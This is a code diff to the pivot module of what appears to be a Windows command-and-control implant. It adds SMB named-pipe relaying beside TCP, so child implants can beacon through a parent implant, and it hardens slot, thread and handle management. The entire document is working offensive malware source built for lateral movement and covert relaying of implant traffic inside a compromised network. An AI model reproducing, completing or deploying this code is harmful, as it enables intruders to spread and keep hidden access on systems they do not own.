@@ -19,6 +19,8 @@
 
 #include "pic_api.h"
 #include "pic_alloc.h"
+#include "smb.h"
+#include "transport.h"
 #include "util.h"
 #include "wire.h"
 
@@ -29,8 +31,11 @@
  * IMPLANT_NET_TIMEOUT so a dead child never stalls the beacon loop. */
 #define PIVOT_RECV_TIMEOUT_MS 120000
 /* A relayed child frame bigger than this is dropped (the declared body
- * length is attacker-controlled until the frame is read). */
-#define PIVOT_MAX_FRAME (32u * 1024u * 1024u)
+ * length is attacker-controlled until the frame is read). Capped well
+ * under the server's 16 MiB raw-TCP check-in body limit: a relay rides
+ * INSIDE the parent's check-in, so one child frame plus the parent's own
+ * identity/results/overhead must stay below what the server accepts. */
+#define PIVOT_MAX_FRAME (8u * 1024u * 1024u)
 /* Slot reaping (pivot_sweep): an orphan (carrying check-in acked, no
  * RS_RELAY seen) lives this long; a frame stuck behind a failing
  * transport this long. */
@@ -47,6 +52,8 @@ typedef struct {
     int      in_use;
     uint64_t rel_id;     /* monotonic per parent process; never reused */
     UINT_PTR sock;
+    int      is_pipe;    /* socket and named-pipe endpoints share slot logic */
+    HANDLE   thread;     /* reader thread handle (NULL once closed/joined) */
     uint8_t *frame;      /* queued child frame (complete, header incl.) */
     size_t   frame_len;
     int      queued;     /* 1 once the reader thread stored a frame */
@@ -64,9 +71,14 @@ typedef struct {
 
 static pivot_slot g_slots[PIVOT_MAX_SLOTS];
 static volatile LONG g_lock; /* spinlock; first thing touched, never reset */
-static UINT_PTR g_listener;  /* 0 when not running */
+static UINT_PTR g_listener;  /* TCP listener; unused for SMB */
+static HANDLE g_accept_thread; /* joinable at stop (was leaked before) */
 static uint32_t g_port;
 static int g_running;
+static int g_listener_kind;  /* 1 = TCP, 2 = SMB named pipe */
+static char *g_smb_path;
+static int g_smb_allow_all;
+static HANDLE g_smb_cancel;  /* wakes all SMB connect/read/write waits */
 static volatile LONG g_accepting; /* accept thread keeps running */
 static uint64_t g_next_rel_id = 1;
 
@@ -93,8 +105,12 @@ static ULONGLONG pv_now(void)
 
 /* Receives exactly len bytes, or -1 on socket error/close/timeout. Each
  * recv is bounded by the slot's SO_RCVTIMEO. */
-static int pv_recv_exact(UINT_PTR s, void *out, size_t len)
+static int pv_recv_exact(UINT_PTR s, void *out, size_t len, int is_pipe)
 {
+    if (is_pipe) {
+        return smb_read_exact((HANDLE)s, out, len, PIVOT_RECV_TIMEOUT_MS,
+                              g_smb_cancel);
+    }
     size_t got = 0;
     char *p = (char *)out;
     while (got < len) {
@@ -117,8 +133,12 @@ static int pv_recv_exact(UINT_PTR s, void *out, size_t len)
  * loop until the whole frame is out, resuming after WSAEINTR. The reply
  * write is bounded by SO_SNDTIMEO, so a stalled child cannot wedge the
  * beacon loop. */
-static int pv_send_all(UINT_PTR s, const void *data, size_t len)
+static int pv_send_all(UINT_PTR s, const void *data, size_t len, int is_pipe)
 {
+    if (is_pipe) {
+        return smb_write_all((HANDLE)s, data, len, IMPLANT_NET_TIMEOUT,
+                             g_smb_cancel);
+    }
     const char *p = (const char *)data;
     size_t sent = 0;
     while (sent < len) {
@@ -142,22 +162,54 @@ static void pv_set_timeout(UINT_PTR s, int sockopt, DWORD ms)
     api.setsockopt(s, SOL_SOCKET, sockopt, (const char *)&ms, sizeof(ms));
 }
 
+static void pv_close_endpoint(UINT_PTR endpoint, int is_pipe)
+{
+    if (endpoint == 0 || endpoint == PV_BAD_SOCK) {
+        return;
+    }
+    if (is_pipe) {
+        smb_close_server((HANDLE)endpoint);
+    } else {
+        api.closesocket(endpoint);
+    }
+}
+
+static void pv_cancel_endpoint(UINT_PTR endpoint, int is_pipe)
+{
+    if (is_pipe) {
+        smb_cancel_io((HANDLE)endpoint);
+    }
+}
+
 /* ------------------------------------------------------------------ */
 /* slot lifecycle                                                     */
 /* ------------------------------------------------------------------ */
 
 /* Frees a slot the CALLER still owns the exclusivity for (accept-side
  * failure / reader-thread give-up): rel_id must still match, or stop /
- * sweep already recycled the index. */
+ * sweep already recycled the index. The reader-thread case closes its
+ * OWN thread handle (CloseHandle on the running thread is legal - the
+ * thread object outlives the handle). */
 static void pivot_slot_drop(uint32_t idx, uint64_t rel_id)
 {
     pivot_slot *slot = &g_slots[idx];
+    UINT_PTR sock = PV_BAD_SOCK;
+    HANDLE thread = NULL;
+    int is_pipe = 0;
     pv_lock();
     if (slot->in_use && slot->rel_id == rel_id) {
         slot->in_use = 0;
-        api.closesocket(slot->sock);
+        sock = slot->sock;
+        is_pipe = slot->is_pipe;
+        thread = slot->thread;
+        slot->sock = PV_BAD_SOCK;
+        slot->thread = NULL;
     }
     pv_unlock();
+    pv_close_endpoint(sock, is_pipe);
+    if (thread) {
+        api.CloseHandle(thread);
+    }
 }
 
 /* Reader thread: reads the child's ONE complete frame (the tcp transport
@@ -180,7 +232,7 @@ static DWORD WINAPI pv_relay_thread(LPVOID arg)
     }
 
     uint8_t header[WIRE_HEADER_LEN];
-    if (pv_recv_exact(slot->sock, header, sizeof(header)) != 0 ||
+    if (pv_recv_exact(slot->sock, header, sizeof(header), slot->is_pipe) != 0 ||
         header[0] != WIRE_MAGIC_0 || header[1] != WIRE_MAGIC_1 ||
         header[2] != WIRE_MAGIC_2 || header[3] != WIRE_VERSION) {
         pivot_slot_drop(idx, rel_id);
@@ -204,7 +256,7 @@ static DWORD WINAPI pv_relay_thread(LPVOID arg)
     }
     memcpy(frame, header, WIRE_HEADER_LEN);
     if (body_len && pv_recv_exact(slot->sock, frame + WIRE_HEADER_LEN,
-                                  body_len) != 0) {
+                                  body_len, slot->is_pipe) != 0) {
         xfree(frame);
         pivot_slot_drop(idx, rel_id);
         return 0;
@@ -231,7 +283,7 @@ static DWORD WINAPI pv_relay_thread(LPVOID arg)
 /* Accepts one connection into a free slot and spawns its reader thread.
  * A full table closes the new connection immediately - the child's check-in
  * simply fails and retries on its next beacon. */
-static void pv_spawn_relay(UINT_PTR sock)
+static void pv_spawn_relay(UINT_PTR sock, int is_pipe)
 {
     pv_lock();
     int idx = -1;
@@ -244,13 +296,15 @@ static void pv_spawn_relay(UINT_PTR sock)
     if (idx < 0) {
         pv_unlock();
         debug_log("pivot: slot table full, dropping a connection");
-        api.closesocket(sock);
+        pv_close_endpoint(sock, is_pipe);
         return;
     }
     pivot_slot *slot = &g_slots[idx];
     slot->in_use = 1;
     slot->rel_id = g_next_rel_id++;
     slot->sock = sock;
+    slot->is_pipe = is_pipe;
+    slot->thread = NULL;
     slot->frame = NULL;
     slot->frame_len = 0;
     slot->queued = 0;
@@ -266,14 +320,35 @@ static void pv_spawn_relay(UINT_PTR sock)
     ra->idx = (uint32_t)idx;
     ra->rel_id = rel_id;
 
-    /* A silent child frees its own slot after the recv timeout; the reply
-     * write is bounded so a dead child cannot stall the beacon. */
-    pv_set_timeout(sock, SO_RCVTIMEO, PIVOT_RECV_TIMEOUT_MS);
-    pv_set_timeout(sock, SO_SNDTIMEO, IMPLANT_NET_TIMEOUT);
+    /* Task children must not inherit the child connection (CreateProcess
+     * runs with handle inheritance for the capture pipes). */
+    if (is_pipe) {
+        api.SetHandleInformation((HANDLE)sock, HANDLE_FLAG_INHERIT, 0);
+    } else {
+        net_sock_no_inherit(sock);
+        /* A silent child frees its own slot after the recv timeout; the
+         * reply write is bounded so a dead child cannot stall the beacon. */
+        pv_set_timeout(sock, SO_RCVTIMEO, PIVOT_RECV_TIMEOUT_MS);
+        pv_set_timeout(sock, SO_SNDTIMEO, IMPLANT_NET_TIMEOUT);
+    }
 
-    if (!api.CreateThread(NULL, 0, pv_relay_thread, ra, 0, NULL)) {
+    HANDLE h = api.CreateThread(NULL, 0, pv_relay_thread, ra, 0, NULL);
+    if (!h) {
         xfree(ra);
         pivot_slot_drop((uint32_t)idx, rel_id);
+        return;
+    }
+    /* Hand the thread handle to the slot so stop/sweep/deliver can join
+     * it before the socket value is recycled (a lagging reader would
+     * otherwise consume a recycled connection's bytes). The reader may
+     * have dropped the slot already: then we own the handle. */
+    pv_lock();
+    if (slot->in_use && slot->rel_id == rel_id && !slot->thread) {
+        slot->thread = h;
+        pv_unlock();
+    } else {
+        pv_unlock();
+        api.CloseHandle(h);
     }
 }
 
@@ -289,7 +364,69 @@ static DWORD WINAPI pv_accept_thread(LPVOID arg)
             api.Sleep(50);
             continue;
         }
-        pv_spawn_relay(s);
+        pv_spawn_relay(s, 0);
+    }
+    return 0;
+}
+
+typedef struct {
+    HANDLE initial; /* both instances are created synchronously at start */
+    HANDLE spare;
+} pv_smb_accept_arg;
+
+static DWORD WINAPI pv_smb_accept_thread(LPVOID arg)
+{
+    pv_smb_accept_arg *aa = (pv_smb_accept_arg *)arg;
+    HANDLE pipe = aa ? aa->initial : INVALID_HANDLE_VALUE;
+    HANDLE spare = aa ? aa->spare : INVALID_HANDLE_VALUE;
+    xfree(aa);
+
+    /* Keep a spare instance available while the current one is connecting.
+     * A second client therefore does not depend on WaitNamedPipe timing;
+     * each connected handle still has one distinct owner thereafter. */
+    while (InterlockedCompareExchange(&g_accepting, 1, 0) != 0) {
+        if (pipe == INVALID_HANDLE_VALUE || !pipe) {
+            pipe = smb_create_server(g_smb_path, g_smb_allow_all);
+            if (pipe == INVALID_HANDLE_VALUE || !pipe) {
+                if (!InterlockedCompareExchange(&g_accepting, 1, 0)) {
+                    break;
+                }
+                api.Sleep(50);
+                continue;
+            }
+        }
+        if (spare == INVALID_HANDLE_VALUE || !spare) {
+            spare = smb_create_server(g_smb_path, g_smb_allow_all);
+        }
+        if (smb_connect_server(pipe, g_smb_cancel, INFINITE) != 0) {
+            smb_close_server(pipe);
+            pipe = spare;
+            spare = INVALID_HANDLE_VALUE;
+            if (!InterlockedCompareExchange(&g_accepting, 1, 0)) {
+                break;
+            }
+            continue;
+        }
+        if (!InterlockedCompareExchange(&g_accepting, 1, 0)) {
+            smb_close_server(pipe);
+            if (spare && spare != INVALID_HANDLE_VALUE) {
+                smb_close_server(spare);
+            }
+            pipe = INVALID_HANDLE_VALUE;
+            spare = INVALID_HANDLE_VALUE;
+            break;
+        }
+        /* pv_spawn_relay now owns pipe, including on a full-table or thread
+         * creation failure. The accept thread must not close it again. */
+        pv_spawn_relay((UINT_PTR)pipe, 1);
+        pipe = spare;
+        spare = INVALID_HANDLE_VALUE;
+    }
+    if (pipe && pipe != INVALID_HANDLE_VALUE) {
+        smb_close_server(pipe);
+    }
+    if (spare && spare != INVALID_HANDLE_VALUE) {
+        smb_close_server(spare);
     }
     return 0;
 }
@@ -300,6 +437,11 @@ static DWORD WINAPI pv_accept_thread(LPVOID arg)
 
 int pivot_start(uint32_t port, const char *bind)
 {
+    /* An SMB parent has no transport init to call WSAStartup for TCP
+     * grandchildren. The initialization is idempotent for HTTP/TCP parents. */
+    if (net_wsa_init() != 0) {
+        return -1;
+    }
     if (!api.socket || !api.bind || !api.listen || !api.accept ||
         !api.setsockopt || !api.closesocket || !api.htons ||
         !api.inet_pton || !api.CreateThread || !api.GetTickCount64 ||
@@ -309,9 +451,9 @@ int pivot_start(uint32_t port, const char *bind)
     }
 
     pv_lock();
-    if (g_running && g_port == port) {
+    if (g_running && g_listener_kind == 1 && g_port == port) {
         pv_unlock();
-        return 1; /* already listening on this port: no-op */
+        return 1; /* already listening on this TCP port: no-op */
     }
     int replace = g_running;
     pv_unlock();
@@ -334,6 +476,7 @@ int pivot_start(uint32_t port, const char *bind)
         debug_log("pivot: socket() failed (err=%d)", api.WSAGetLastError());
         return -1;
     }
+    net_sock_no_inherit(ls); /* task children must not inherit the listener */
     /* SO_REUSEADDR keeps a replace-after-TIME_WAIT bindable (Windows
      * semantics: it lifts the exclusive-bind restriction). */
     int one = 1;
@@ -351,20 +494,114 @@ int pivot_start(uint32_t port, const char *bind)
     memset(g_slots, 0, sizeof(g_slots)); /* stop closed the old ones */
     g_listener = ls;
     g_port = port;
+    g_listener_kind = 1;
     g_running = 1;
     InterlockedExchange(&g_accepting, 1);
     pv_unlock();
 
-    if (!api.CreateThread(NULL, 0, pv_accept_thread, NULL, 0, NULL)) {
+    /* The handle is kept (and joined at stop): leaking it made every
+     * listener replacement leak a handle and left shutdown unable to
+     * confirm the acceptor's exit. */
+    HANDLE at = api.CreateThread(NULL, 0, pv_accept_thread, NULL, 0, NULL);
+    if (!at) {
         pv_lock();
         g_running = 0;
+        g_listener_kind = 0;
         InterlockedExchange(&g_accepting, 0);
         g_listener = 0;
         pv_unlock();
         api.closesocket(ls);
         return -1;
     }
+    pv_lock();
+    g_accept_thread = at;
+    pv_unlock();
     debug_log("pivot: listening on %s:%u (%d relay slots%s)", host, port,
+              PIVOT_MAX_SLOTS, replace ? ", replaced previous listener" : "");
+    return 0;
+}
+
+int pivot_start_smb(const char *pipe, int allow_all)
+{
+    char normalized[SMB_PIPE_PATH_MAX + 1];
+    if (!smb_apis_ready() || !api.CreateEventA || !api.SetEvent ||
+        !api.CreateThread || !api.GetTickCount64 ||
+        smb_normalize_path(pipe, 1, normalized, sizeof(normalized)) != 0) {
+        debug_log("pivot: SMB API slots or pipe path unresolved");
+        return -1;
+    }
+
+    pv_lock();
+    if (g_running && g_listener_kind == 2 && g_smb_path &&
+        strcmp(g_smb_path, normalized) == 0 &&
+        g_smb_allow_all == !!allow_all) {
+        pv_unlock();
+        return 1; /* same local pipe and ACL: no replacement */
+    }
+    int replace = g_running;
+    pv_unlock();
+    if (replace) {
+        pivot_stop();
+    }
+
+    /* Create the first instance before publishing the listener. The accept
+     * thread owns it from this point until it is transferred to a slot. */
+    HANDLE initial = smb_create_server(normalized, allow_all);
+    if (initial == INVALID_HANDLE_VALUE || !initial) {
+        debug_log("pivot: CreateNamedPipeA failed for %s (error %lu)",
+                  normalized, (unsigned long)api.GetLastError());
+        return -1;
+    }
+    HANDLE spare = smb_create_server(normalized, allow_all);
+    if (spare == INVALID_HANDLE_VALUE || !spare) {
+        smb_close_server(initial);
+        return -1;
+    }
+    HANDLE cancel = api.CreateEventA(NULL, TRUE, FALSE, NULL);
+    char *path_copy = xstrdup(normalized);
+    pv_smb_accept_arg *aa = (pv_smb_accept_arg *)xmalloc(sizeof(*aa));
+    if (!cancel || !path_copy || !aa) {
+        if (cancel) api.CloseHandle(cancel);
+        smb_close_server(initial);
+        smb_close_server(spare);
+        xfree(path_copy);
+        xfree(aa);
+        return -1;
+    }
+    aa->initial = initial;
+    aa->spare = spare;
+
+    pv_lock();
+    memset(g_slots, 0, sizeof(g_slots)); /* stop closed the old ones */
+    g_smb_path = path_copy;
+    g_smb_allow_all = !!allow_all;
+    g_smb_cancel = cancel;
+    g_port = 0;
+    g_listener_kind = 2;
+    g_running = 1;
+    InterlockedExchange(&g_accepting, 1);
+    pv_unlock();
+
+    HANDLE at = api.CreateThread(NULL, 0, pv_smb_accept_thread, aa, 0, NULL);
+    if (!at) {
+        pv_lock();
+        g_running = 0;
+        g_listener_kind = 0;
+        InterlockedExchange(&g_accepting, 0);
+        g_smb_path = NULL;
+        g_smb_cancel = NULL;
+        pv_unlock();
+        smb_close_server(initial);
+        smb_close_server(spare);
+        api.CloseHandle(cancel);
+        xfree(path_copy);
+        xfree(aa);
+        return -1;
+    }
+    pv_lock();
+    g_accept_thread = at;
+    pv_unlock();
+    debug_log("pivot: listening on %s (%d relay slots%s)", normalized,
               PIVOT_MAX_SLOTS, replace ? ", replaced previous listener" : "");
     return 0;
 }
@@ -376,24 +613,81 @@ int pivot_stop(void)
         pv_unlock();
         return -1;
     }
+    const int kind = g_listener_kind;
+    HANDLE cancel = g_smb_cancel;
     g_running = 0;
     InterlockedExchange(&g_accepting, 0);
     UINT_PTR ls = g_listener;
     g_listener = 0;
-    /* Close every slot; reader threads re-check their rel_id under the
-     * lock and back off (a recycled index can never be double-freed). */
+    HANDLE at = g_accept_thread;
+    g_accept_thread = NULL;
+    pv_unlock();
+
+    /* No new slot can appear after the acceptor exits. TCP retains its
+     * close-to-wake behavior; SMB instead wakes every overlapped wait and
+     * lets each owner drain it before closing the handle. */
+    if (kind == 1) {
+        api.closesocket(ls);
+        if (at) {
+            /* Closing the listening socket wakes accept. Do not leave the
+             * acceptor able to populate a slot after the stop slot sweep. */
+            api.WaitForSingleObject(at, INFINITE);
+        }
+    } else if (kind == 2 && cancel) {
+        api.SetEvent(cancel);
+    }
+    if (at) {
+        if (kind == 2) {
+            api.WaitForSingleObject(at, INFINITE);
+        }
+        api.CloseHandle(at);
+    }
+
     for (int i = 0; i < PIVOT_MAX_SLOTS; i++) {
         pivot_slot *slot = &g_slots[i];
-        if (slot->in_use) {
-            slot->in_use = 0;
-            xfree(slot->frame);
-            slot->frame = NULL;
-            slot->queued = 0;
-            api.closesocket(slot->sock);
+        UINT_PTR sock;
+        HANDLE thread;
+        int is_pipe;
+        pv_lock();
+        if (!slot->in_use) {
+            pv_unlock();
+            continue;
+        }
+        slot->in_use = 0;
+        xfree(slot->frame);
+        slot->frame = NULL;
+        slot->queued = 0;
+        sock = slot->sock;
+        is_pipe = slot->is_pipe;
+        thread = slot->thread;
+        slot->sock = PV_BAD_SOCK;
+        slot->thread = NULL;
+        pv_unlock();
+        pv_cancel_endpoint(sock, is_pipe);
+        if (!is_pipe) {
+            api.closesocket(sock); /* wakes the blocked TCP reader */
+        }
+        if (thread) {
+            /* A cancelled pipe operation completes before its OVERLAPPED
+             * storage can be released. Do not recycle the handle while the
+             * reader can still be using it. */
+            api.WaitForSingleObject(thread, is_pipe ? INFINITE : 5000);
+            api.CloseHandle(thread);
+        }
+        if (is_pipe) {
+            pv_close_endpoint(sock, is_pipe);
         }
     }
-    pv_unlock();
-    api.closesocket(ls);
+    if (kind == 2) {
+        if (cancel) {
+            api.CloseHandle(cancel);
+        }
+        xfree(g_smb_path);
+        g_smb_path = NULL;
+        g_smb_cancel = NULL;
+        g_smb_allow_all = 0;
+    }
+    g_listener_kind = 0;
     debug_log("pivot: listener stopped");
     return 0;
 }
@@ -426,21 +720,24 @@ size_t pivot_relay_refs(pivot_relay_ref *out)
     return n;
 }
 
-void pivot_clear_relays(void)
+void pivot_ack_relays(const uint64_t *rel_ids, size_t n)
 {
-    pv_lock();
-    for (int i = 0; i < PIVOT_MAX_SLOTS; i++) {
-        pivot_slot *slot = &g_slots[i];
-        if (slot->in_use && slot->queued) {
-            xfree(slot->frame);
-            slot->frame = NULL;
-            slot->frame_len = 0;
-            /* The slots stay until their reply arrives (orphan state);
-             * the sweep clock starts at the ack. */
-            slot->tick = pv_now();
+    for (size_t k = 0; k < n; k++) {
+        pv_lock();
+        for (int i = 0; i < PIVOT_MAX_SLOTS; i++) {
+            pivot_slot *slot = &g_slots[i];
+            if (slot->in_use && slot->queued && slot->rel_id == rel_ids[k]) {
+                xfree(slot->frame);
+                slot->frame = NULL;
+                slot->frame_len = 0;
+                /* The slots stay until their reply arrives (orphan
+                 * state); the sweep clock starts at the ack. */
+                slot->tick = pv_now();
+                break;
+            }
         }
+        pv_unlock();
     }
-    pv_unlock();
 }
 
 int pivot_deliver(uint64_t rel_id, const void *frame, size_t len)
@@ -458,6 +755,9 @@ int pivot_deliver(uint64_t rel_id, const void *frame, size_t len)
         return 0; /* stale/desynced rel_id: the parent session goes on */
     }
     UINT_PTR sock = slot->sock;
+    HANDLE thread = slot->thread;
+    int is_pipe = slot->is_pipe;
+    int was_queued = slot->queued;
     /* Take the slot out of the table first: the (bounded) reply write
      * below needs no lock, and nothing references the slot afterwards. */
     slot->in_use = 0;
@@ -465,13 +765,34 @@ int pivot_deliver(uint64_t rel_id, const void *frame, size_t len)
     slot->frame = NULL;
     slot->frame_len = 0;
     slot->queued = 0;
+    slot->sock = PV_BAD_SOCK;
+    slot->thread = NULL;
     pv_unlock();
 
-    int ok = pv_send_all(sock, frame, len);
-    api.closesocket(sock);
+    int ok = pv_send_all(sock, frame, len, is_pipe);
+    if (!is_pipe) {
+        api.closesocket(sock);
+    }
+    if (thread) {
+        /* A QUEUED slot's reader already stored its frame and stopped
+         * touching the endpoint, so no join is needed - just release the
+         * handle. The defensive non-queued case gets cancellation first. */
+        if (!was_queued) {
+            pv_cancel_endpoint(sock, is_pipe);
+            api.WaitForSingleObject(thread, is_pipe ? INFINITE : 5000);
+        }
+        api.CloseHandle(thread);
+    }
+    if (is_pipe) {
+        pv_close_endpoint(sock, is_pipe);
+    }
     if (ok != 0) {
-        debug_log("pivot: reply write to relay id %llu failed (err=%d)",
-                  (unsigned long long)rel_id, api.WSAGetLastError());
+        DWORD error = is_pipe ? api.GetLastError()
+                              : (DWORD)(api.WSAGetLastError
+                                            ? api.WSAGetLastError() : 0);
+        (void)error; /* debug_log is compiled out in release builds */
+        debug_log("pivot: reply write to relay id %llu failed (err=%lu)",
+                  (unsigned long long)rel_id, (unsigned long)error);
     } else {
         debug_log("pivot: delivered reply for relay id %llu (%lu bytes)",
                   (unsigned long long)rel_id, (unsigned long)len);
@@ -482,24 +803,44 @@ int pivot_deliver(uint64_t rel_id, const void *frame, size_t len)
 void pivot_sweep(void)
 {
     ULONGLONG now = pv_now();
-    pv_lock();
     for (int i = 0; i < PIVOT_MAX_SLOTS; i++) {
         pivot_slot *slot = &g_slots[i];
+        UINT_PTR sock;
+        HANDLE thread;
+        int is_pipe = 0;
+        int reaped;
+        pv_lock();
         if (!slot->in_use || !slot->queued) {
+            pv_unlock();
             continue; /* CONNECTED slots self-clean on the recv timeout */
         }
         ULONGLONG age = now - slot->tick;
         int orphan = !slot->frame && age > PIVOT_ORPHAN_MS;
         int stuck = slot->frame && age > PIVOT_QUEUED_MS;
-        if (orphan || stuck) {
+        reaped = orphan || stuck;
+        if (reaped) {
             slot->in_use = 0;
             xfree(slot->frame);
             slot->frame = NULL;
             slot->queued = 0;
-            api.closesocket(slot->sock);
+            sock = slot->sock;
+            is_pipe = slot->is_pipe;
+            thread = slot->thread;
+            slot->sock = PV_BAD_SOCK;
+            slot->thread = NULL;
+        }
+        pv_unlock();
+        if (reaped) {
+            pv_cancel_endpoint(sock, is_pipe);
+            pv_close_endpoint(sock, is_pipe);
+            if (thread) {
+                /* QUEUED: the reader stored its frame (or gave up) and
+                 * no longer touches the socket - release the handle
+                 * without a join. */
+                api.CloseHandle(thread);
+            }
             debug_log("pivot: reaped %s relay slot %u",
                       orphan ? "orphaned" : "stuck", i);
         }
     }
-    pv_unlock();
 }
